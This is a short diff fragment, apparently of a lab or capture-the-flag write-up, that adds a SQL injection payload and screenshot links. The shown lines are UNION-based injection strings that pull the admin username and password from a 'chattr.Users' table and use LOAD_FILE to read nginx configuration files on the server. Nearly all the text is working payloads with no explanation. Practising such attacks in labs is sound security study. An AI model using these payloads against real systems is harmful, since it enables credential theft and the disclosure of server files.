@@ -17,3 +17,5 @@ cn') union select 1,2,Username,Password from chattr.Users where Username='admin'
 cn') union select 1,2,LOAD_FILE("/etc/nginx/nginx.conf"),4-- -
 
 <img width="1417" height="552" alt="image" src="https://github.com/user-attachments/assets/f6cb6c49-a7dc-4644-99c7-642dc60c409c" />
+cn') union select 1,2,LOAD_FILE("/etc/nginx/sites-enabled/default"),4-- -
+<img width="1416" height="263" alt="image" src="https://github.com/user-attachments/assets/c0af5783-fad0-4112-8193-251f7184551b" />
